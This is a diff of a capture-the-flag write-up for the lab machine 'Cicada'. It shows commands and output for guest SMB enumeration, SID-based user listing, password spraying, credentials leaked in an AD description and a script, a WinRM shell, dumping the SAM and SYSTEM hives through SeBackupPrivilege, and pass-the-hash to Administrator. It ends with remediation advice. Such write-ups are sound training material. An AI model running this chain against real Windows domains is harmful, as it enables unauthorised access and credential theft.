@@ -4,11 +4,11 @@ date: 2026-03-07
 tags: [windows, active-directory, smb, password-spray, SeBackupPrivilege, pass-the-hash]
 difficulty: easy
 platform: HTB
-description: "Beginner-friendly Windows AD box: anonymous SMB enumeration leads to default credentials, password spraying finds a foothold, and SeBackupPrivilege escalates to Administrator via SAM dump."
+description: "Beginner-friendly Windows AD box: guest access to SMB leads to a default password, password spraying finds a foothold, and SeBackupPrivilege escalates to Administrator via SAM dump."
 summary: "A default password on an open HR share grows into SeBackupPrivilege and the SAM hashes"
 featured: false
 scene: cicada
-chain: ["Anonymous SMB", "Default creds", "Password spray", "SeBackupPrivilege", "Administrator"]
+chain: ["Guest SMB", "Default creds", "Password spray", "SeBackupPrivilege", "Administrator"]
 ---
 
 ## Overview
@@ -22,18 +22,17 @@ chain: ["Anonymous SMB", "Default creds", "Password spray", "SeBackupPrivilege",
 
 ## TL;DR
 
-- Anonymous SMB access to HR share → default password in `Notice from HR.txt`
-- `impacket-lookupsid` to enumerate AD users → password spray hits `michael.wrightson`
-- AD description field leaks `david.orelious` credentials
-- David's DEV share contains `Backup_script.ps1` with `emily.oscars` credentials
-- Evil-WinRM as Emily → `SeBackupPrivilege` → dump SAM + SYSTEM hives → Administrator NTLM
-- Pass-the-hash via Evil-WinRM → root
+- The guest account may read the `HR` share, and a letter to new employees holds the default password
+- I list all users as guest and try that password on everyone. `michael.wrightson` never changed it
+- As Michael I can read the user descriptions. `david.orelious` wrote his password in his own
+- David can open the `DEV` share, where a backup script contains the password of `emily.oscars`
+- Emily may log in over WinRM and has `SeBackupPrivilege`, so she can copy the registry with the Administrator hash
 
 ## Tools Used
 
-- nmap, crackmapexec, smbclient, impacket-lookupsid, impacket-secretsdump, evil-winrm
+nmap, CrackMapExec, smbclient, impacket-lookupsid, impacket-secretsdump, evil-winrm
 
-## Setup / Notes
+## Setup
 
 ```bash
 echo "10.129.102.130 cicada.htb" | sudo tee -a /etc/hosts
@@ -70,31 +69,47 @@ Host script results:
 |_clock-skew: mean: 7h00m00s, deviation: 0s, median: 7h00m00s
 ```
 
-Classic DC fingerprint: Kerberos, LDAP, SMB, WinRM. Hostname `CICADA-DC`, domain `cicada.htb`, the name we added to `/etc/hosts` in the setup.
+Kerberos, LDAP and the name `CICADA-DC` tell me this is a domain controller, for the domain `cicada.htb`. There is no website, so I started with the file shares on port 445. Port 5985 is WinRM. I kept that one in mind for later: with the right account it gives me a shell.
 
 ---
 
 ## Enumeration
 
-### SMB: Anonymous Access
+### Guest can read the HR share
 
-Try without credentials first:
+I first tried the shares without any username.
 
 ```bash
 crackmapexec smb cicada.htb --shares
 ```
 
-![Anonymous SMB: access denied](/images/writeups/cicada/1.png)
+```
+SMB  10.129.102.130  445  CICADA-DC  [*] Windows 10.0 Build 20348 x64 (name:CICADA-DC) (domain:cicada.htb) (signing:True) (SMBv1:False)
+SMB  10.129.102.130  445  CICADA-DC  [-] Error getting user: list index out of range
+SMB  10.129.102.130  445  CICADA-DC  [-] Error enumerating shares: STATUS_USER_SESSION_DELETED
+```
 
-Denied. Try guest:
+That failed. Windows also has a built-in guest account, which is normally turned off. I tried it with an empty password.
 
 ```bash
 crackmapexec smb cicada.htb -u guest -p '' --shares
 ```
 
-![Guest login: HR share readable](/images/writeups/cicada/2.png)
+```
+SMB  10.129.102.130  445  CICADA-DC  [+] cicada.htb\guest:
+SMB  10.129.102.130  445  CICADA-DC  [*] Enumerated shares
+SMB  10.129.102.130  445  CICADA-DC  Share           Permissions     Remark
+SMB  10.129.102.130  445  CICADA-DC  -----           -----------     ------
+SMB  10.129.102.130  445  CICADA-DC  ADMIN$                          Remote Admin
+SMB  10.129.102.130  445  CICADA-DC  C$                              Default share
+SMB  10.129.102.130  445  CICADA-DC  DEV
+SMB  10.129.102.130  445  CICADA-DC  HR              READ
+SMB  10.129.102.130  445  CICADA-DC  IPC$            READ            Remote IPC
+SMB  10.129.102.130  445  CICADA-DC  NETLOGON                        Logon server share
+SMB  10.129.102.130  445  CICADA-DC  SYSVOL                          Logon server share
+```
 
-Guest has READ on `HR`. Connect with smbclient:
+Guest works here. `HR` and `DEV` are not standard shares, and `HR` is open to me.
 
 ```bash
 smbclient //cicada.htb/HR
@@ -102,17 +117,15 @@ smbclient //cicada.htb/HR
 
 ```
 smb: \> dir
+  .                                   D        0  Thu Mar 14 12:29:09 2024
+  ..                                  D        0  Thu Mar 14 12:21:29 2024
+  Notice from HR.txt                  A     1266  Wed Aug 28 17:31:48 2024
+
+                4168447 blocks of size 4096. 472303 blocks available
+smb: \> get "Notice from HR.txt"
 ```
 
-![HR share contents](/images/writeups/cicada/3.png)
-
-There's a `Notice from HR.txt`. Download it:
-
-```bash
-get "Notice from HR.txt"
-```
-
-Contents reveal the default onboarding password:
+It is a letter for new employees:
 
 ```
 Dear new hire!
@@ -145,21 +158,54 @@ Best regards,
 Cicada Corp
 ```
 
-Password found: `Cicada$M6Corpb*@Lp#nZp!8`
+The letter looks like a template, so probably every new employee starts with this password and has to change it themselves. There is a good chance that someone forgot.
 
-### AD User Enumeration
+### Guest can also list every user
 
-We have a password, but no users. We can't apply the password to anyone yet. A useful tool called `lookupsid` will try to brute force the **Windows Security Identifiers** (SIDs) of any users in the domain. Each user has a unique SID. To enumerate the domain, we specify the guest user and `-no-pass` because we have no password:
+I had a password but no names to try it on. In Windows every account has a security identifier (SID). It is the SID of the domain with a number behind it, and that number goes up with each new account. `lookupsid` asks the server for the name behind one number after another. Guest is allowed to ask.
 
 ```bash
 impacket-lookupsid 'cicada.htb/guest'@cicada.htb -no-pass
 ```
 
-![lookupsid output](/images/writeups/cicada/4.png)
+```
+[*] Brute forcing SIDs at cicada.htb
+[*] StringBinding ncacn_np:cicada.htb[\pipe\lsarpc]
+[*] Domain SID is: S-1-5-21-917908876-1423158569-3159038727
+498: CICADA\Enterprise Read-only Domain Controllers (SidTypeGroup)
+500: CICADA\Administrator (SidTypeUser)
+501: CICADA\Guest (SidTypeUser)
+502: CICADA\krbtgt (SidTypeUser)
+512: CICADA\Domain Admins (SidTypeGroup)
+513: CICADA\Domain Users (SidTypeGroup)
+514: CICADA\Domain Guests (SidTypeGroup)
+515: CICADA\Domain Computers (SidTypeGroup)
+516: CICADA\Domain Controllers (SidTypeGroup)
+517: CICADA\Cert Publishers (SidTypeAlias)
+518: CICADA\Schema Admins (SidTypeGroup)
+519: CICADA\Enterprise Admins (SidTypeGroup)
+520: CICADA\Group Policy Creator Owners (SidTypeGroup)
+521: CICADA\Read-only Domain Controllers (SidTypeGroup)
+522: CICADA\Cloneable Domain Controllers (SidTypeGroup)
+525: CICADA\Protected Users (SidTypeGroup)
+526: CICADA\Key Admins (SidTypeGroup)
+527: CICADA\Enterprise Key Admins (SidTypeGroup)
+553: CICADA\RAS and IAS Servers (SidTypeAlias)
+571: CICADA\Allowed RODC Password Replication Group (SidTypeAlias)
+572: CICADA\Denied RODC Password Replication Group (SidTypeAlias)
+1000: CICADA\CICADA-DC$ (SidTypeUser)
+1101: CICADA\DnsAdmins (SidTypeAlias)
+1102: CICADA\DnsUpdateProxy (SidTypeGroup)
+1103: CICADA\Groups (SidTypeGroup)
+1104: CICADA\john.smoulder (SidTypeUser)
+1105: CICADA\sarah.dantelia (SidTypeUser)
+1106: CICADA\michael.wrightson (SidTypeUser)
+1108: CICADA\david.orelious (SidTypeUser)
+1109: CICADA\Dev Support (SidTypeGroup)
+1601: CICADA\emily.oscars (SidTypeUser)
+```
 
-That's a lot of output. At the bottom we can already see some users, but to make sure we have all of them, we run it again and filter to only `SidTypeUser` entries, then strip everything except the usernames with `sed`, and pipe into `users.txt`:
-
-Filter to just user accounts and save:
+I only need the users, so I ran it again, kept the lines with `SidTypeUser` and cut out everything around the name.
 
 ```bash
 impacket-lookupsid 'cicada.htb/guest'@cicada.htb -no-pass \
@@ -167,65 +213,107 @@ impacket-lookupsid 'cicada.htb/guest'@cicada.htb -no-pass \
   | sed 's/.*\\\(.*\) (SidTypeUser)/\1/' > users.txt
 ```
 
-![users.txt created](/images/writeups/cicada/5.png)
+### One password, every user
 
-### Password Spray
-
-Spray the default password against every user:
+Trying one password on many accounts is called password spraying. Every account gets only one wrong try, so the chance of locking someone out is much smaller than when I try many passwords on one account.
 
 ```bash
 crackmapexec smb cicada.htb -u users.txt -p 'Cicada$M6Corpb*@Lp#nZp!8'
 ```
 
-![Password spray: michael.wrightson hits](/images/writeups/cicada/6.png)
+```
+SMB  10.129.102.130  445  CICADA-DC  [-] cicada.htb\Administrator:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+SMB  10.129.102.130  445  CICADA-DC  [-] cicada.htb\Guest:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+SMB  10.129.102.130  445  CICADA-DC  [-] cicada.htb\krbtgt:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+SMB  10.129.102.130  445  CICADA-DC  [-] cicada.htb\CICADA-DC$:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+SMB  10.129.102.130  445  CICADA-DC  [-] cicada.htb\john.smoulder:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+SMB  10.129.102.130  445  CICADA-DC  [-] cicada.htb\sarah.dantelia:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+SMB  10.129.102.130  445  CICADA-DC  [+] cicada.htb\michael.wrightson:Cicada$M6Corpb*@Lp#nZp!8
+```
 
-`michael.wrightson` never changed the default password.
+`michael.wrightson` still uses the default password. CrackMapExec stops at the first hit, so this run says nothing about David and Emily.
 
-### Enumerate as Michael
+### A mistake in my own notes
 
-Check Michael's share access:
+I wanted to know which shares Michael can open. My screenshot shows what I really typed:
 
-![Michael has no extra share access](/images/writeups/cicada/7.png)
+```bash
+crackmapexec smb cicada.htb -u michael -p '' --shares
+```
 
-No new shares. But we can use his credentials to enumerate all users and their AD attributes:
+```
+SMB  10.129.102.130  445  CICADA-DC  [+] cicada.htb\michael:
+```
+
+That is not his username, and there is no password. The server still answered with a green `[+]` and exactly the shares guest had. With the guest account turned on, Windows lets an unknown name in as guest. So this was never a test of Michael's account, only guest with another name on it.
+
+It did not change the route, because the next step does use his real login.
+
+### A password in a description field
+
+A normal domain user may read almost everything about other users. I asked for the list as Michael.
 
 ```bash
 crackmapexec smb cicada.htb -u michael.wrightson -p 'Cicada$M6Corpb*@Lp#nZp!8' --users
 ```
 
-![AD users: david.orelious has password in description](/images/writeups/cicada/8.png)
+```
+SMB  10.129.102.130  445  CICADA-DC  [+] cicada.htb\michael.wrightson:Cicada$M6Corpb*@Lp#nZp!8
+SMB  10.129.102.130  445  CICADA-DC  [*] Trying to dump local users with SAMRPC protocol
+SMB  10.129.102.130  445  CICADA-DC  [+] Enumerated domain user(s)
+SMB  10.129.102.130  445  CICADA-DC  cicada.htb\Administrator          Built-in account for administering the computer/domain
+SMB  10.129.102.130  445  CICADA-DC  cicada.htb\Guest                  Built-in account for guest access to the computer/domain
+SMB  10.129.102.130  445  CICADA-DC  cicada.htb\krbtgt                 Key Distribution Center Service Account
+SMB  10.129.102.130  445  CICADA-DC  cicada.htb\john.smoulder
+SMB  10.129.102.130  445  CICADA-DC  cicada.htb\sarah.dantelia
+SMB  10.129.102.130  445  CICADA-DC  cicada.htb\michael.wrightson
+SMB  10.129.102.130  445  CICADA-DC  cicada.htb\david.orelious         Just in case I forget my password is aRt$Lp#7t*VQ!3
+SMB  10.129.102.130  445  CICADA-DC  cicada.htb\emily.oscars
+```
 
-`david.orelious` has his password stored in the AD description field: `aRt$Lp#7t*VQ!3`
+David left himself a reminder. The description field looks private, but every user in the domain can read it.
 
 ---
 
-## Exploit
+## Foothold: from David to Emily
 
-### David's DEV Share
+### A backup script on the DEV share
 
-Check what David can access:
+`DEV` was closed to guest, so I checked whether David can open it.
 
 ```bash
 crackmapexec smb cicada.htb -u david.orelious -p 'aRt$Lp#7t*VQ!3' --shares
 ```
 
-![David has READ on DEV share](/images/writeups/cicada/9.png)
+```
+SMB  10.129.102.130  445  CICADA-DC  [+] cicada.htb\david.orelious:aRt$Lp#7t*VQ!3
+SMB  10.129.102.130  445  CICADA-DC  [*] Enumerated shares
+SMB  10.129.102.130  445  CICADA-DC  Share           Permissions     Remark
+SMB  10.129.102.130  445  CICADA-DC  -----           -----------     ------
+SMB  10.129.102.130  445  CICADA-DC  ADMIN$                          Remote Admin
+SMB  10.129.102.130  445  CICADA-DC  C$                              Default share
+SMB  10.129.102.130  445  CICADA-DC  DEV             READ
+SMB  10.129.102.130  445  CICADA-DC  HR              READ
+SMB  10.129.102.130  445  CICADA-DC  IPC$            READ            Remote IPC
+SMB  10.129.102.130  445  CICADA-DC  NETLOGON        READ            Logon server share
+SMB  10.129.102.130  445  CICADA-DC  SYSVOL          READ            Logon server share
+```
 
-Connect and list:
+He can, and there is one file in it.
 
 ```bash
 smbclient //cicada.htb/DEV -U 'david.orelious%aRt$Lp#7t*VQ!3'
 ```
 
-![DEV share: Backup_script.ps1 found](/images/writeups/cicada/10.png)
-
-Download the script:
-
-```bash
-get Backup_script.ps1
 ```
+smb: \> ls
+  .                                   D        0  Thu Mar 14 12:31:39 2024
+  ..                                  D        0  Thu Mar 14 12:21:29 2024
+  Backup_script.ps1                   A      601  Wed Aug 28 17:28:22 2024
 
-Inside the full script:
+                4168447 blocks of size 4096. 471151 blocks available
+smb: \> get Backup_script.ps1
+```
 
 ```powershell
 $sourceDirectory = "C:\smb"
@@ -241,55 +329,80 @@ Compress-Archive -Path $sourceDirectory -DestinationPath $backupFilePath
 Write-Host "Backup completed successfully. Backup file saved to: $backupFilePath"
 ```
 
-Emily's credentials are hardcoded in the script, a classic mistake when automation scripts are left in shared locations.
+The script turns a password into a `SecureString`, which sounds safe, but the password itself is on the same line. The strange part is that the script never uses it. `$credentials` does not come back after it is made, so Emily's password is in here for nothing.
 
-### WinRM as Emily
+### Emily can log in
 
-Confirm Emily has `ADMIN$` access:
+I checked her shares first.
 
 ```bash
 crackmapexec smb cicada.htb -u emily.oscars -p 'Q!3@Lp#M6b*7t*Vt' --shares
 ```
 
-![Emily: ADMIN$ access confirmed](/images/writeups/cicada/11.png)
+```
+SMB  10.129.102.130  445  CICADA-DC  [+] cicada.htb\emily.oscars:Q!3@Lp#M6b*7t*Vt
+SMB  10.129.102.130  445  CICADA-DC  [*] Enumerated shares
+SMB  10.129.102.130  445  CICADA-DC  Share           Permissions     Remark
+SMB  10.129.102.130  445  CICADA-DC  -----           -----------     ------
+SMB  10.129.102.130  445  CICADA-DC  ADMIN$          READ            Remote Admin
+SMB  10.129.102.130  445  CICADA-DC  C$              READ,WRITE      Default share
+SMB  10.129.102.130  445  CICADA-DC  DEV
+SMB  10.129.102.130  445  CICADA-DC  HR              READ
+SMB  10.129.102.130  445  CICADA-DC  IPC$            READ            Remote IPC
+SMB  10.129.102.130  445  CICADA-DC  NETLOGON        READ            Logon server share
+SMB  10.129.102.130  445  CICADA-DC  SYSVOL          READ            Logon server share
+```
 
-Log in via WinRM:
+`ADMIN$` and `C$` are open to her, and those are not for normal users. That made her worth trying on the WinRM port I had saved from the scan.
 
 ```bash
 evil-winrm -u emily.oscars -p 'Q!3@Lp#M6b*7t*Vt' -i cicada.htb
 ```
 
-![Evil-WinRM shell as Emily](/images/writeups/cicada/12.png)
-
 ```
-cd ..\Desktop
-cat user.txt
+Info: Establishing connection to remote endpoint
+*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\Documents>
 ```
 
-![user.txt captured](/images/writeups/cicada/userflag.png)
+`user.txt` is on her desktop.
 
 ---
 
 ## Privilege Escalation: SeBackupPrivilege
 
-```bash
-whoami /priv
+### What this account is allowed to do
+
+```
+*Evil-WinRM* PS C:\Users\emily.oscars.CICADA\Desktop> whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                    State
+============================= ============================== =======
+SeBackupPrivilege             Back up files and directories  Enabled
+SeRestorePrivilege            Restore files and directories  Enabled
+SeShutdownPrivilege           Shut down the system           Enabled
+SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
+SeIncreaseWorkingSetPrivilege Increase a process working set Enabled
 ```
 
-![SeBackupPrivilege enabled](/images/writeups/cicada/priv.png)
+### Why this leads to Administrator
 
-`SeBackupPrivilege` lets you read any file on the system, bypassing ACLs, including the SAM and SYSTEM registry hives which contain local password hashes.
+A backup program has to read every file, also files its user normally may not open. That is what `SeBackupPrivilege` is for: Windows skips the permission check when reading. Whoever has it can copy the most protected files on the machine.
+
+The most interesting ones are two parts of the registry. `SAM` holds the password hashes of the local accounts. They are encrypted with a key that is stored in `SYSTEM`, so I needed both.
+
+### Copy the registry and read the hash
 
 ```powershell
-reg save hklm\sam sam
 reg save hklm\system system
+reg save hklm\sam sam
 download sam
 download system
 ```
 
-![SAM and SYSTEM downloaded](/images/writeups/cicada/13.png)
-
-Back on your machine, extract hashes:
+Back on my own machine I combined the two.
 
 ```bash
 impacket-secretsdump -sam sam -system system local
@@ -305,27 +418,49 @@ DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c0
 [*] Cleaning up...
 ```
 
-A lot of information, but we only want the `Administrator` NTLM hash. That's the last segment of the line: `2b87e7c93a3e8a0ea4a581937016f341`
+### Why a local hash works on a domain controller
 
-### Pass-the-Hash
+This step is less obvious than it looks. On a domain controller the domain accounts are not in `SAM`, but in a database called `NTDS.dit`. The Administrator in `SAM` is a separate account that only exists to repair the machine.
+
+It worked anyway, most likely because both accounts have the same password. On a domain where they differ, I would have to use the same privilege to copy `NTDS.dit`.
+
+### Log in with the hash
+
+Windows accepts the NT hash in place of the password, so I did not have to crack it.
 
 ```bash
 evil-winrm -u Administrator -H 2b87e7c93a3e8a0ea4a581937016f341 -i cicada.htb
 ```
 
-![root.txt as Administrator](/images/writeups/cicada/root.png)
+```
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> ls
+
+    Directory: C:\Users\Administrator\Desktop
+
+Mode                LastWriteTime         Length Name
+----                -------------         ------ ----
+-ar---        10/3/2025  11:31 AM             34 root.txt
+```
 
 ---
 
 ## Lessons Learned
 
-- Always try anonymous and guest SMB access, HR shares often hold sensitive onboarding docs
-- AD description fields are frequently abused for credential storage, always enumerate with `--users`
-- Default passwords stick: spray them against all users, not just the one they were issued to
-- `SeBackupPrivilege` is a direct path to NTLM hashes via SAM/SYSTEM, treat it like local admin
+Nothing on this box needed an exploit. It is a chain of passwords that people left in the wrong place: a letter, a description field and a script. Each one opened the door to the next, so with every new account I looked again at what it could read.
+
+I also learned to read the username in my own command. A green `[+]` means that the server accepted the login, not that I am the user I had in mind.
+
+If this were a real network, I would advise the owner to:
+
+- Turn off the guest account, which gave me both the letter and the list of users
+- Give every new employee a unique password that has to be changed at the first login
+- Search the description fields and scripts for passwords, and change every password that turns up
+- Give backup rights to a separate account that cannot log in over WinRM
 
 ## References
 
-- [SeBackupPrivilege abuse](https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/privileged-groups-and-token-privileges.html)
-- [Impacket](https://github.com/SecureAuthCorp/impacket)
-- [Evil-WinRM](https://github.com/Hackplayers/evil-winrm)
+- [Microsoft: SeBackupPrivilege](https://learn.microsoft.com/en-us/windows/win32/secauthz/privilege-constants)
+- [Microsoft: how security identifiers work](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/understand-security-identifiers)
+- [Microsoft: the separate administrator account of a domain controller](https://learn.microsoft.com/en-us/troubleshoot/windows-server/active-directory/reset-directory-services-restore-mode-admin-pwd)
+- [HackTricks: abusing privileged groups and tokens](https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/privileged-groups-and-token-privileges.html)
+- [Impacket](https://github.com/fortra/impacket) and [Evil-WinRM](https://github.com/Hackplayers/evil-winrm)
